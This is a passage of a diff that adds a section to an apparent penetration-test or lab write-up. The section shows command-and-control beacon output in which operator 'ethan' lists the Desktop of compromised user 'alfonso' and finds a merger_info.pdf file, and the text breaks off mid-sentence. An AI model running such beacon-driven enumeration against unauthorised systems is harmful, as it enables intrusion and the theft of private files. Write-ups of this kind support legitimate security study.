@@ -211,3 +211,24 @@ Then i get a beacon
 +--- Task [38943cf5] closed ----------------------------------------------------------+
 ```
 
+# Enumeration as `alfonso` through beacon
+
+```python
++--- Task [99ae6ad3] closed ----------------------------------------------------------+
+
+[27/12 17:50:29] ethan [edb636f7] beacon > ls
+[27/12 17:50:29] [*] Task: list files
+[27/12 17:50:34] [*] Agent called server, sent [18 bytes]
+[27/12 17:50:34] [+] Listing 'C:\Users\alfonso\Desktop'
+ Type     Size           Last Modified         Name
+ ----     ---------      ----------------      ----
+          0.28 Kb        12/10/2025 21:22      desktop.ini
+          0.51 Kb        21/06/2016 15:36      EC2 Feedback.website
+          0.54 Kb        21/06/2016 15:36      EC2 Microsoft Windows Guide.website
+          1.57 Kb        12/10/2025 21:23      merger_info.pdf
+          2.25 Kb        12/10/2025 21:22      Microsoft Edge.lnk
+
++--- Task [edb636f7] closed ----------------------------------------------------------+
+```
+
+There is a p
